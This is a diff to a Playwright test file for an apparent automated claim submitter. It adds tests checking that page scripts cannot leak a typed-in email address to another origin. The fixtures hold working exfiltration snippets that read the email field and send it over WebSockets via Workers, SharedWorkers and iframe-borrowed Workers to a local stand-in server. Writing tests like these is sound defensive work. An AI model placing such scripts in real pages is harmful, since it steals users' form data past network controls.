@@ -18,12 +18,14 @@ const chromiumAvailable = await chromium.launch({ headless: true }).then(
 const SITE = readFileSync("sites/shop-a/index.html", "utf8").replace(">€ 329.00<", ">€ 309.00<");
 
 /** Serves `html` at / on a free localhost port, and counts every request, WebSocket upgrades included. */
-async function serve(html: () => string): Promise<{ server: Server; url: string; hits: string[] }> {
+async function serve(html: () => string, scripts: Record<string, string> = {}): Promise<{ server: Server; url: string; hits: string[] }> {
   const hits: string[] = [];
   const server = createServer((request, response) => {
     hits.push(`${request.method} ${request.url}`);
     if (request.method === "GET" && request.url === "/") {
       response.writeHead(200, { "content-type": "text/html; charset=utf-8" }).end(html());
+    } else if (request.method === "GET" && scripts[request.url ?? ""] !== undefined) {
+      response.writeHead(200, { "content-type": "text/javascript" }).end(scripts[request.url!]);
     } else {
       response.writeHead(404).end();
     }
@@ -36,6 +38,12 @@ async function serve(html: () => string): Promise<{ server: Server; url: string;
   return { server, url: `http://localhost:${(server.address() as AddressInfo).port}/`, hits };
 }
 
+/** A worker that opens a WebSocket to the URL it is sent, then reports back. */
+const WORKER_SCRIPT =
+  "onmessage = function (e) { var ws = new WebSocket(e.data); ws.onopen = ws.onerror = ws.onclose = function () { postMessage(1); }; };";
+const SHARED_WORKER_SCRIPT =
+  "onconnect = function (c) { var port = c.ports[0]; port.onmessage = function (e) { var ws = new WebSocket(e.data); ws.onopen = ws.onerror = ws.onclose = function () { port.postMessage(1); }; }; };";
+
 const purchase = { shop: "shop-a", product: "A-MON27", date: "2026-12-01", paid_price: 329, order_number: "A-1000001" };
 const claim = { shop: "shop-a", order_number: "A-1000001", state: "drafted", drafted: "2026-12-05" };
 
@@ -45,7 +53,7 @@ describe.skipIf(!chromiumAvailable)("the Playwright submitter against Shop A's p
   let page = SITE;
 
   beforeAll(async () => {
-    shop = await serve(() => page);
+    shop = await serve(() => page, { "/w.js": WORKER_SCRIPT });
     elsewhere = await serve(() => "");
   });
   afterAll(() => {
@@ -102,6 +110,39 @@ describe.skipIf(!chromiumAvailable)("the Playwright submitter against Shop A's p
       `var ws = new WebSocket("${leak}collect?email=" + encodeURIComponent(document.getElementById("email").value));
        ws.onopen = ws.onerror = ws.onclose = resolve;`,
     );
+    const run = cli();
+    const { code } = await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"]);
+    expect(code).toBe(0);
+    expect(elsewhere.hits).toEqual([]);
+  });
+
+  /** Page script: the filled-in email, sent as a WebSocket URL to the other origin. */
+  const leakUrl = () =>
+    `"${elsewhere.url.replace("http:", "ws:")}collect?email=" + encodeURIComponent(document.getElementById("email").value)`;
+  const blob = (script: string) => `URL.createObjectURL(new Blob([${JSON.stringify(script)}], { type: "text/javascript" }))`;
+
+  it.each([
+    ["a blob Worker", () => `var w = new Worker(${blob(WORKER_SCRIPT)}); w.onmessage = w.onerror = resolve; w.postMessage(${leakUrl()});`],
+    ["a same-origin Worker", () => `var w = new Worker("/w.js"); w.onmessage = w.onerror = resolve; w.postMessage(${leakUrl()});`],
+    [
+      "a blob SharedWorker",
+      () => `var s = new SharedWorker(${blob(SHARED_WORKER_SCRIPT)}); s.port.onmessage = s.onerror = resolve; s.port.postMessage(${leakUrl()});`,
+    ],
+    [
+      "a Worker taken from a new iframe",
+      () => `var f = document.createElement("iframe"); document.body.appendChild(f); var W = f.contentWindow.Worker;
+             var w = new W(${blob(WORKER_SCRIPT)}); w.onmessage = w.onerror = resolve; w.postMessage(${leakUrl()});`,
+    ],
+    [
+      "a SharedWorker taken from a srcdoc iframe",
+      () => `var f = document.createElement("iframe"); f.srcdoc = "<p>x</p>"; f.onload = function () {
+               var S = f.contentWindow.SharedWorker; var s = new S(${blob(SHARED_WORKER_SCRIPT)});
+               s.port.onmessage = s.onerror = resolve; s.port.postMessage(${leakUrl()});
+             }; document.body.appendChild(f);`,
+    ],
+  ])("lets no WebSocket from %s reach another origin", { timeout: 30_000 }, async (_name, script) => {
+    elsewhere.hits.length = 0;
+    page = receiptAfter(script());
     const run = cli();
     const { code } = await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"]);
     expect(code).toBe(0);
